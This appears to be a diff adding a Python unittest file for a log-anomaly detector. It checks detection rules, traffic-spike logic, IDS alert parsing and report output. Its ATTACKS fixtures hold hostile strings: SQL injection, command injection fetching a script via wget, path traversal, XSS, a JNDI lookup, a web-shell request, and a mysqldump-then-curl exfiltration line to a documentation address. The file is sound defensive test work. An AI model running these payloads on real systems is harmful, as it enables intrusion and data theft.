@@ -1,0 +1,320 @@
+"""Stage 11 (E1-E9): the entity mapper's anomalies. Invented fixtures only (documentation addresses)."""
+import json
+import re
+import shutil
+import sqlite3
+import sys
+import tempfile
+import time
+import unittest
+from datetime import datetime, timezone
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parents[1]
+sys.path.insert(0, str(ROOT))
+sys.path.insert(0, str(ROOT / "tests"))
+
+from test_mapper_stream import graph, stream_copy  # noqa: E402
+
+from voyager.analyzers.anomalies import detect, report, rules  # noqa: E402
+
+IP, DST, EXT = "203.0.113.7", "198.51.100.20", "203.0.113.9"
+H0 = int(datetime(2026, 10, 20, tzinfo=timezone.utc).timestamp())
+
+
+def iso(h, m=0):
+    return datetime.fromtimestamp(H0 + h * 3600 + m * 60, timezone.utc).strftime("%Y-%m-%dT%H:%M:%S.000+00:00")
+
+
+ATTACKS = {
+    "web.sqli": ["GET /item.php?id=1%27%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1",
+                 "GET /p?id=1' AND SLEEP(5)-- HTTP/1.1"],
+    "web.cmd": [f"GET /cgi-bin/x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1", "proc=cmd.exe /c whoami"],
+    "web.traversal": ["GET /download?file=../../../../etc/passwd HTTP/1.1"],
+    "web.xss": ["GET /search?q=<script>alert(1)</script> HTTP/1.1"],
+    "web.injection": [f"ua=\"${{jndi:ldap://{EXT}/a}}\"", "GET /page?name={{7*7}} HTTP/1.1"],
+    "web.shell": ["POST /uploads/x.php?cmd=id HTTP/1.1"],
+    "leak.key": ["-----BEGIN RSA PRIVATE KEY----- MIIEow"],
+    "leak.secret": ["config db_password=S3cretValue1 loaded", "key AKIAABCDEFGHIJKLMNOP used"],
+    "leak.tool": ["mysqldump -u root --all-databases > /tmp/a.sql", "tar czf /tmp/www.tgz /var/www",
+                  f"curl -T /tmp/a.sql ftp://{EXT}/"],
+}
+BENIGN = ["GET /union-station/select.html HTTP/1.1", f"sshd: Failed password for jdoe from {IP} port 22",
+          "user login password=****** ok", "password= empty", "select count(*) from users",
+          "GET /img/../logo.png HTTP/1.1", "the script ran at noon", "onboarding=1 step=2",
+          "GET /docs/tar-guide.html HTTP/1.1", "secret=REDACTED"]
+
+EVE = json.dumps({"timestamp": "2026-10-21T17:00:00.000000+0000", "event_type": "alert", "src_ip": IP,
+                  "src_port": 51515, "dest_ip": DST, "dest_port": 80, "proto": "TCP",
+                  "alert": {"signature_id": 2006446, "signature": "ET WEB_SERVER SQL Injection Attempt",
+                            "category": "Web Application Attack", "severity": 1}})
+FAST = (f"10/21/2026-17:02:00.000000  [**] [1:2010935:3] ET SCAN Suspicious inbound [**] "
+        f"[Classification: Potentially Bad Traffic] [Priority: 2] {{TCP}} {IP}:4444 -> {DST}:1433")
+
+
+class RulesTest(unittest.TestCase):
+    def test_each_rule_has_its_fixture(self):
+        for rid, raws in ATTACKS.items():
+            for raw in raws:
+                with self.subTest(rid=rid, raw=raw):
+                    self.assertIn(rid, rules.match(raw))
+
+    def test_benign_look_alikes_match_nothing(self):
+        for raw in BENIGN:
+            with self.subTest(raw=raw):
+                self.assertEqual(rules.match(raw), [])
+
+    def test_every_rule_states_its_criterion(self):
+        for r in rules.RULES:
+            self.assertTrue(r.criterion and r.title and r.cat in rules.CATS and r.sev in ("high", "medium", "low"))
+
+    def test_ids_alerts(self):
+        a = rules.ids_alert(EVE)
+        self.assertEqual((a["signature"], a["src"], a["dst"], a["sev"]),
+                         ("ET WEB_SERVER SQL Injection Attempt", IP, DST, "high"))
+        f = rules.ids_alert(FAST)
+        self.assertEqual((f["signature"], f["src"], f["dst"], f["sev"]), ("ET SCAN Suspicious inbound", IP, DST, "medium"))
+        self.assertIsNone(rules.ids_alert(json.dumps({"event_type": "flow", "src_ip": IP})))
+        self.assertIsNone(rules.ids_alert("GET /alert HTTP/1.1"))
+
+    def test_bytes(self):
+        self.assertEqual(rules.bytes_of(f'{IP} - - [21/Oct/2026:10:00:00 +0000] "GET /a HTTP/1.1" 200 5120 "-" "x"'), 5120)
+        self.assertEqual(rules.bytes_of("action=allow bytes_out=777 bytes_in=10"), 787)
+        self.assertEqual(rules.bytes_of("sc-bytes=12 cs-bytes=3"), 15)
+        self.assertIsNone(rules.bytes_of("nothing here 200 300"))
+
+    def test_cost_per_event(self):
+        lines = ([f'{IP} - - [21/Oct/2026:10:00:{i % 60:02d} +0000] "GET /shop/item/{i}?ref=home HTTP/1.1" 200 {i} '
+                  f'"https://www.example.com/" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"' for i in range(2000)]
+                 + [f"action=allow src={IP} dst={DST} dport=443 bytes_out={i} rule=web-out" for i in range(1000)])
+        best = None
+        for _ in range(3):
+            t = time.perf_counter()
+            for raw in lines:
+                rules.scan(raw)
+            el = (time.perf_counter() - t) / len(lines) * 1e6
+            best = el if best is None else min(best, el)
+        self.assertLess(best, 25.0)
+
+
+class SpikeTest(unittest.TestCase):
+    def series(self, vals):
+        return {H0 + i * 3600: v for i, v in enumerate(vals) if v}
+
+    def test_one_burst_over_a_steady_series(self):
+        vals = [5] * 48
+        vals[30] = vals[31] = 80
+        s = detect.spikes(self.series(vals))
+        self.assertEqual(len(s), 1)
+        self.assertEqual((s[0]["t0"], s[0]["t1"], s[0]["peak"], s[0]["total"], s[0]["median"]),
+                         (H0 + 30 * 3600, H0 + 32 * 3600 - 1, 80, 160, 5))
+        self.assertGreaterEqual(s[0]["z"], 5)
+
+    def test_steady_short_and_sparse_series_give_none(self):
+        self.assertEqual(detect.spikes(self.series([5] * 48)), [])
+        short = [5] * 20
+        short[10] = 90
+        self.assertEqual(detect.spikes(self.series(short)), [])
+        sparse = [0] * 48
+        for i in (2, 20, 30):
+            sparse[i] = 40
+        self.assertEqual(detect.spikes(self.series(sparse)), [])
+
+    def test_volume_needs_a_megabyte(self):
+        vals = [100] * 48
+        vals[40] = 900_000
+        self.assertEqual(detect.spikes(self.series(vals), min_n=detect.MIN_BYTES), [])
+        vals[40] = 5_000_000
+        self.assertEqual(len(detect.spikes(self.series(vals), min_n=detect.MIN_BYTES)), 1)
+
+
+def access(h, m, path, size=1000):
+    return {"_time": iso(h, m), "host": "web-01", "sourcetype": "access", "index": "web",
+            "_raw": f'{IP} - - [x] "GET {path} HTTP/1.1" 200 {size} "-" "agent"'}
+
+
+def build_case(src):
+    """One value (IP) searched alone: a steady web source with a burst hour, a firewall, a sparse source, an IDS
+    source that starts late with a burst; raw pulls of the web and IDS sources."""
+    src = Path(src)
+    seeds = [{"value": IP, "slug": "01_ip", "earliest": "-7d", "latest": "now", "done": True}]
+    src.mkdir(parents=True)
+    (src / "case.json").write_text(json.dumps({"seeds": seeds}), encoding="utf-8")
+    st1 = []
+    for h in range(48):
+        st1.append({"index": "web", "sourcetype": "access", "_time": iso(h), "count": "80" if h == 30 else "5"})
+        st1.append({"index": "net", "sourcetype": "fw:traffic", "_time": iso(h), "count": "3"})
+    for h in (2, 20, 30):
+        st1.append({"index": "os", "sourcetype": "cron", "_time": iso(h), "count": "40"})
+    for h in range(40, 48):
+        st1.append({"index": "ids", "sourcetype": "suricata", "_time": iso(h), "count": "60" if h == 40 else "2"})
+    d = src / "seeds" / "01_ip" / "stage1"
+    d.mkdir(parents=True)
+    (d / "part-0001.jsonl").write_text("".join(json.dumps(r) + "\n" for r in st1), encoding="utf-8")
+
+    def pull(name, meta, rows):
+        f = src / "seeds" / "01_ip" / "raw" / name
+        f.mkdir(parents=True)
+        (f / "node.json").write_text(json.dumps(meta), encoding="utf-8")
+        (f / "part-0001.jsonl").write_text("".join(json.dumps(r) + "\n" for r in rows), encoding="utf-8")
+
+    web = [access(h, 10, "/index.html", 50_000_000 if h == 44 else 1000) for h in range(48)]
+    web.append(access(41, 5, "/item.php?id=1%27%20UNION%20SELECT%20password%20FROM%20users--"))
+    web.append(access(12, 5, "/union-station/select.html"))
+    pull("web__access", {"index": "web", "sourcetype": "access"}, web)
+    ids = [{"_time": iso(41, 0), "host": "sensor-1", "sourcetype": "suricata", "index": "ids", "_raw": EVE}]
+    pull("ids__suricata", {"index": "ids", "sourcetype": "suricata"}, ids)
+
+
+class CaseTest(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        cls.tmp = tempfile.mkdtemp()
+        src = Path(cls.tmp) / "src"
+        build_case(src)
+        cls.ed = Path(cls.tmp) / "case"
+        stream_copy(src, cls.ed)
+        cls.res = detect.analyse(cls.ed)
+
+    @classmethod
+    def tearDownClass(cls):
+        shutil.rmtree(cls.tmp, ignore_errors=True)
+
+    def find(self, cat, source=None):
+        return [f for f in self.res["findings"] if f["cat"] == cat and (source is None or f["source"] == source)]
+
+    def test_event_spike_with_its_criterion(self):
+        sp = self.find("spike")
+        self.assertEqual([(f["source"], f["t0"], f["value"]) for f in sp], [("web · access", H0 + 30 * 3600, IP)])
+        self.assertIn("median", sp[0]["criterion"])
+
+    def test_late_source_is_new_and_high(self):
+        new = self.find("new")
+        self.assertEqual([(f["source"], f["sev"], f["t0"]) for f in new], [("ids · suricata", "high", H0 + 40 * 3600)])
+
+    def test_volume_spike(self):
+        self.assertEqual([(f["source"], f["t0"]) for f in self.find("volume")], [("web · access", H0 + 44 * 3600)])
+        # a flat byte series has a MAD of 0: its z-score is huge and is shown as a bound, not in exponent notation
+        self.assertIn("z ≥ 1,000", self.find("volume")[0]["detail"])
+        self.assertNotIn("e+", self.find("volume")[0]["detail"])
+
+    def test_web_attack_hit_and_not_the_look_alike(self):
+        web = self.find("web")
+        self.assertEqual([(f["rule"], f["source"], f["count"]) for f in web], [("web.sqli", "web · access", 1)])
+        raws = [self.res["hits"][i]["raw"] for i in web[0]["hits"]]
+        self.assertTrue(all("UNION" in r for r in raws))
+
+    def test_ids_alert_cross_checked(self):
+        ids = self.find("ids")
+        self.assertEqual(len(ids), 1)
+        rel = {r["source"]: r["count"] for r in ids[0]["related"]}
+        self.assertEqual(rel.get("web · access"), 2)           # 41:05 and 41:10, within 15 minutes of 41:00
+        self.assertNotIn("ids · suricata", rel)
+        self.assertTrue(any(o["rule"] == "web.sqli" for o in ids[0]["detections"]))
+
+    def test_no_note_for_a_current_store(self):
+        self.assertEqual(self.res["notes"], [])
+
+    def test_report_workbook_and_facts(self):
+        out = Path(self.tmp) / "out"
+        out.mkdir(exist_ok=True)
+        summary = report.write_all(out, self.res, "Case: Anomalies")
+        html = (out / "anomalies_report.html").read_text(encoding="utf-8")
+        self.assertIn("UNION", html)
+        self.assertIn("ET WEB_SERVER SQL Injection Attempt", html)
+        self.assertTrue((out / "anomalies_events.xlsx").is_file())
+        facts = json.loads((out / "anomalies_facts.json").read_text(encoding="utf-8"))
+        self.assertEqual(facts["analyzer"], "anomalies")
+        self.assertTrue(any(e["kind"] == "detection" for e in facts["entities"]))
+        self.assertEqual(summary["findings"], len(self.res["findings"]))
+
+    def test_graph_carries_detections(self):
+        g = graph(self.ed)
+        cats = {d["cat"] for d in g["detections"]}
+        self.assertTrue({"spike", "new", "web", "ids", "volume"} <= cats)
+        ids = [d for d in g["detections"] if d["cat"] == "ids"][0]
+        self.assertTrue(any(n["id"] == ids["node"] for n in g["nodes"]))
+        s = graph(self.ed, "--sanitize")
+        blob = json.dumps(s["detections"])
+        self.assertNotIn(IP, blob)
+        self.assertNotIn("item.php", blob)          # raw events stay out; rule criteria are generic text
+        self.assertNotIn("access", blob)
+        self.assertTrue(all(set(d) <= {"cat", "sev", "title", "criterion", "t0", "t1", "count", "node"}
+                            for d in s["detections"]))
+
+    def test_earlier_store_still_gives_timeline_anomalies(self):
+        old = Path(self.tmp) / "old"
+        shutil.copytree(self.ed, old)
+        con = sqlite3.connect(old / "mapper.db")
+        for t in ("anom_run", "anom_hit", "anom_vol"):
+            con.execute(f"DROP TABLE {t}")
+        con.commit()
+        con.close()
+        res = detect.analyse(old)
+        cats = {f["cat"] for f in res["findings"]}
+        self.assertTrue({"spike", "new"} <= cats)
+        self.assertFalse(cats & {"web", "ids", "volume"})
+        self.assertTrue(any("Release 9" in n for n in res["notes"]))
+
+
+class GroupTest(unittest.TestCase):
+    def test_a_finding_names_the_values_its_events_hold(self):
+        """Values searched together or alone give the same findings: a pattern finding names the mapped values its
+        events contain, not every value of the search that pulled them."""
+        tmp = Path(tempfile.mkdtemp())
+        try:
+            src = tmp / "src"
+            build_case(src)
+            other = "cb.example.org"
+            (src / "seeds" / "01_ip").rename(src / "g1")
+            (src / "groups").mkdir()
+            (src / "g1").rename(src / "groups" / "g1")
+            seeds = [{"value": IP, "slug": "01_ip", "group": "g1", "earliest": "-7d", "latest": "now", "done": True},
+                     {"value": other, "slug": "02_cb", "group": "g1", "earliest": "-7d", "latest": "now",
+                      "done": True}]
+            (src / "case.json").write_text(json.dumps({"seeds": seeds, "groups": {"g1": {"values": [IP, other]}}}),
+                                           encoding="utf-8")
+            stream_copy(src, tmp / "case")
+            res = detect.analyse(tmp / "case")
+            web = [f for f in res["findings"] if f["cat"] == "web"]
+            self.assertTrue(web)
+            self.assertEqual({f["value"] for f in web}, {IP})
+        finally:
+            shutil.rmtree(tmp, ignore_errors=True)
+
+
+class NoCapTest(unittest.TestCase):
+    def test_every_hit_reaches_the_report(self):
+        hits = [{"t": H0 + i, "idx": "web", "st": "access", "host": "h", "run": "r", "rules": ["web.xss"],
+                 "raw": f"GET /q?<script>{i}</script>"} for i in range(1200)]
+        res = {"findings": [{"cat": "web", "sev": "medium", "rule": "web.xss", "title": "Script injection",
+                             "criterion": "c", "source": "web · access", "idx": "web", "st": "access", "value": "",
+                             "t0": H0, "t1": H0 + 1199, "count": 1200, "detail": "", "hits": list(range(1200)),
+                             "related": [], "detections": []}],
+               "hits": hits, "notes": [], "series": {}, "period": [H0, H0 + 1199]}
+        with tempfile.TemporaryDirectory() as d:
+            report.write_all(d, res, "t")
+            html = (Path(d) / "anomalies_report.html").read_text(encoding="utf-8")
+            self.assertIn("<script>1199</script>".replace("<", "\\u003c").replace(">", "\\u003e"), html)
+            import zipfile
+            with zipfile.ZipFile(Path(d) / "anomalies_events.xlsx") as z:
+                events = z.read("xl/worksheets/sheet2.xml").decode("utf-8")
+            self.assertEqual(events.count("<row "), 1201)          # the header and every event
+            self.assertIn("1199", events)
+
+    def test_report_timeline_draws_the_sources_hourly(self):
+        t = (ROOT / "templates" / "reports" / "anomalies_report_template.html").read_text(encoding="utf-8")
+        self.assertIn("D.series", t)                               # E7: the sources' hourly events, findings marked
+
+
+class TemplateTest(unittest.TestCase):
+    def test_resizable_fit_and_save(self):
+        t = (ROOT / "templates" / "reports" / "pivot_graph_template.html").read_text(encoding="utf-8")
+        for needle in ('id="split-side"', 'id="split-tl"', "localStorage", "Fit lanes", "Save timeline",
+                       "prefers-color-scheme:dark", "D.detections"):
+            self.assertIn(needle, t)
+        self.assertIsNone(re.search(r"#tl\{[^}]*height:190px", t))
+
+
+if __name__ == "__main__":
+    unittest.main()
